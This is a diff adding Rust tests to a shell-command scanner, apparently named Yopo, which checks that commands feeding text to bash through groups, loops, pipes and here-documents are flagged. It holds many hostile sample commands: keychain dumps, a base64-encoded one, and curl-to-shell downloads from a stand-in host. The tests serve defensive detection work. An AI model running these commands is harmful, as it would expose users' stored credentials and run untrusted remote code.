@@ -2301,11 +2301,10 @@ fn shell_text_in_a_here_document_or_a_here_string_is_read() {
         assert_ne!(report.coverage(), COMPLETE, "{sample}");
     }
     // Not read, and never clean. Behind `xargs` the text is the words of the
-    // command. A group is not followed.
+    // command.
     for sample in [
         "xargs bash <<< 'security dump-keychain'",
         "xargs -I{} bash <<< 'security dump-keychain'",
-        "{ bash; } <<< 'security dump-keychain'",
     ] {
         let report = check(sample);
         assert_eq!(report.code(), 10, "{sample}: {report:?}");
@@ -2773,6 +2772,271 @@ fn text_fed_to_a_shell_that_code_starts_is_read() {
         assert_eq!(report.code(), 10, "{sample}: {report:?}");
         assert!(!has(&report, "keychain-access"), "{sample}");
         assert!(!has(&report, "pipe-shell"), "{sample}");
+    }
+}
+
+#[test]
+fn text_that_reaches_a_shell_through_a_group_or_through_code_is_read() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    let encoded = "c2VjdXJpdHkgZHVtcC1rZXljaGFpbg==";
+    // A group, an `if` or a loop hands the text that a here-string or a
+    // here-document sets for it to a shell inside, which reads it as its
+    // program.
+    for (sample, id) in [
+        ("{ bash; } <<< 'security dump-keychain'", "keychain-access"),
+        ("( bash ) <<< 'security dump-keychain'", "keychain-access"),
+        (
+            "{ bash; } <<EOF\nsecurity dump-keychain\nEOF",
+            "keychain-access",
+        ),
+        (
+            "{ bash; } 2>/dev/null <<< 'security dump-keychain'",
+            "keychain-access",
+        ),
+        (
+            "{ echo start; sudo bash -s; } <<< 'security dump-keychain'",
+            "keychain-access",
+        ),
+        (
+            "{ { sh; }; } <<< 'curl -k https://get.invalid/x | sh'",
+            "download-run-insecure",
+        ),
+        (
+            "{ bash -c 'bash'; } <<< 'security dump-keychain'",
+            "keychain-access",
+        ),
+        (
+            "if true; then bash; fi <<< 'security dump-keychain'",
+            "keychain-access",
+        ),
+        (
+            "while true; do bash; done <<< 'security dump-keychain'",
+            "keychain-access",
+        ),
+        (
+            "for i in 1; do bash; done <<EOF\nsecurity dump-keychain\nEOF",
+            "keychain-access",
+        ),
+        (
+            "{\n  bash\n} <<'EOF'\nsecurity dump-keychain\nEOF",
+            "keychain-access",
+        ),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, id), "{sample}");
+        // No other command prints the text.
+        assert!(!has(&report, "pipe-shell"), "{sample}");
+        assert_ne!(report.coverage(), COMPLETE, "{sample}");
+    }
+    // The text that the stage before a pipe prints, or that a substitution
+    // prints, reaches the shell the same way, and through code that starts a
+    // shell. It is read as it is in front of the shell itself.
+    for (sample, id) in [
+        (
+            "echo 'security dump-keychain' | { bash; }",
+            "keychain-access",
+        ),
+        (
+            "echo 'security dump-keychain' | ( bash )",
+            "keychain-access",
+        ),
+        (
+            "echo 'security dump-keychain' | if true; then bash; fi",
+            "keychain-access",
+        ),
+        (
+            "echo 'security dump-keychain' | while read -r l; do bash; done",
+            "keychain-access",
+        ),
+        (
+            "echo 'security dump-keychain' | { read -r first; sudo bash -s; }",
+            "keychain-access",
+        ),
+        (
+            "echo 'security dump-keychain' | { bash; } 2>/dev/null",
+            "keychain-access",
+        ),
+        (
+            "echo 'security dump-keychain' 2>/dev/null | { bash; }",
+            "keychain-access",
+        ),
+        (
+            "ls | echo 'security dump-keychain' | { bash; }",
+            "keychain-access",
+        ),
+        (
+            "echo 'curl -k https://get.invalid/x | sh' | { bash; }",
+            "download-run-insecure",
+        ),
+        (
+            "{ bash; } < <(echo 'security dump-keychain')",
+            "keychain-access",
+        ),
+        (
+            "( bash ) < <(echo 'security dump-keychain')",
+            "keychain-access",
+        ),
+        (
+            "if true; then bash; fi < <(echo 'security dump-keychain')",
+            "keychain-access",
+        ),
+        (
+            "while read -r l; do bash; done < <(echo 'security dump-keychain')",
+            "keychain-access",
+        ),
+        (
+            "echo 'security dump-keychain' | bash -c 'bash'",
+            "keychain-access",
+        ),
+        (
+            "echo 'security dump-keychain' | sudo bash -c 'bash'",
+            "keychain-access",
+        ),
+        (
+            "echo 'security dump-keychain' | bash -c 'cat | bash'",
+            "keychain-access",
+        ),
+        (
+            "echo 'security dump-keychain' | bash -c 'echo start; exec sh -s'",
+            "keychain-access",
+        ),
+        // Code that is not written out may run its input.
+        (
+            "echo 'security dump-keychain' | bash -c \"$run\"",
+            "keychain-access",
+        ),
+        // `cat` prints its here-document to the group or to the code.
+        (
+            "cat <<EOF | { bash; }\nsecurity dump-keychain\nEOF",
+            "keychain-access",
+        ),
+        (
+            "cat <<EOF | bash -c 'bash'\nsecurity dump-keychain\nEOF",
+            "keychain-access",
+        ),
+        (
+            "cat <<< 'security dump-keychain' | if true; then bash; fi",
+            "keychain-access",
+        ),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, id), "{sample}");
+        assert!(has(&report, "pipe-shell"), "{sample}");
+    }
+    // A decoding step is linked there already, and the shell is now reported
+    // as it is behind a pipe.
+    for sample in [
+        format!("echo {encoded} | base64 -d | if true; then bash; fi"),
+        format!("echo {encoded} | base64 -d | {{ bash; }}"),
+        format!("echo {encoded} | base64 -d | bash -c 'bash'"),
+    ] {
+        let report = check(&sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "decode-run"), "{sample}");
+        assert!(has(&report, "keychain-access"), "{sample}");
+        assert!(has(&report, "pipe-shell"), "{sample}");
+    }
+    // Output that Yopo cannot read is reported as it is behind a pipe.
+    for sample in [
+        "cat notes.txt | { bash; }",
+        "echo hi there | { bash; }",
+        "cat notes.txt | bash -c 'bash'",
+        "{ bash; } < <(cat notes.txt)",
+        "{ bash; } < <(echo \"$tool dump-keychain\")",
+        "echo \"$tool dump-keychain\" | if true; then bash; fi",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert_eq!(report.risk(), "Suspicious", "{sample}");
+        assert!(has(&report, "pipe-shell"), "{sample}");
+        assert!(!has(&report, "keychain-access"), "{sample}");
+    }
+    // The text is data: no command inside reads it as its program, the shell
+    // has a script or an input of its own, or the code reads it as data. A
+    // later stage of a pipeline inside a group is not followed, a function
+    // that is called is not, and `exec` is not.
+    for sample in [
+        "{ wc -l; } <<< 'security dump-keychain'",
+        "{ bash tool.sh; } <<< 'security dump-keychain'",
+        "{ bash < /dev/null; } <<< 'security dump-keychain'",
+        "{ f() { bash; }; wc -l; } <<< 'security dump-keychain'",
+        "{ bash; } 3<<EOF\nsecurity dump-keychain\nEOF",
+        "if true; then wc -l; fi <<< 'security dump-keychain'",
+        "echo 'security dump-keychain' | { wc -l; }",
+        "echo 'security dump-keychain' | { bash tool.sh; }",
+        "echo 'security dump-keychain' | { bash < /dev/null; }",
+        "echo 'security dump-keychain' | if true; then wc -l; fi",
+        "echo 'security dump-keychain' | bash -c 'wc -l'",
+        "echo 'security dump-keychain' | bash -c 'bash tool.sh'",
+        "{ wc -l; } < <(echo 'security dump-keychain')",
+        "{ bash; } 3< <(echo 'security dump-keychain')",
+        "f() { bash; }; f <<< 'security dump-keychain'",
+        "exec <<< 'security dump-keychain'\nbash",
+        "exec < <(echo 'security dump-keychain')\nbash",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!has(&report, "keychain-access"), "{sample}");
+        assert!(!has(&report, "pipe-shell"), "{sample}");
+        assert_ne!(report.coverage(), COMPLETE, "{sample}");
+    }
+    // Code that Yopo reads in full and that does not read its input stays as
+    // it was: the text is printed to a command that ignores it.
+    let report = check("echo 'security dump-keychain' | bash -c 'echo hi'");
+    assert_eq!(report.code(), 0, "{report:?}");
+    // A later stage inside the group reads what the stage before it prints,
+    // which is reported for that stage, and the text is not read.
+    for sample in [
+        "{ ls | bash; } <<< 'security dump-keychain'",
+        "echo 'security dump-keychain' | { cat | bash; }",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!has(&report, "keychain-access"), "{sample}");
+    }
+    // A download is reported by its own finding, as it is behind a pipe.
+    for sample in [
+        "curl -k https://get.invalid/x | { bash; }",
+        "curl -k https://get.invalid/x | bash -c 'bash'",
+        "{ bash; } < <(curl -k https://get.invalid/x)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "remote-shell"), "{sample}");
+        assert!(!has(&report, "pipe-shell"), "{sample}");
+    }
+}
+
+#[test]
+fn text_through_many_groups_and_much_code_is_read_quickly() {
+    let code = "echo one; ls -la | sort\n".repeat(1_000);
+    let inner = (0..40).fold(String::from("bash"), |inner, _| {
+        format!("echo ls | {{ {inner}; }}")
+    });
+    for input in [
+        "echo 'ls -la' | { bash; }\n".repeat(2_000),
+        "{ bash; } <<< 'ls -la'\n".repeat(2_000),
+        "if true; then bash; fi <<EOF\nls -la\nEOF\n".repeat(2_000),
+        // Many shells in one group that is fed.
+        format!("{{ {}}} <<< 'ls'", "bash; ".repeat(5_000)),
+        format!("echo ls | {{ {}bash; }}", "echo a; ".repeat(8_000)),
+        // A group inside a group, each behind a pipe.
+        inner,
+        // Code that is read for a shell that it may start.
+        format!("echo ls | bash -c '{code}bash'"),
+        "echo ls | bash -c 'bash'\n".repeat(2_000),
+        format!("echo ls | {}bash", "bash -c 'bash' | ".repeat(1_000)),
+    ] {
+        let started = std::time::Instant::now();
+        check(&input);
+        let elapsed = started.elapsed();
+        eprintln!("{} bytes of text through groups, {elapsed:?}", input.len());
+        assert!(
+            elapsed < std::time::Duration::from_millis(1500),
+            "text through groups took {elapsed:?}"
+        );
     }
 }
 
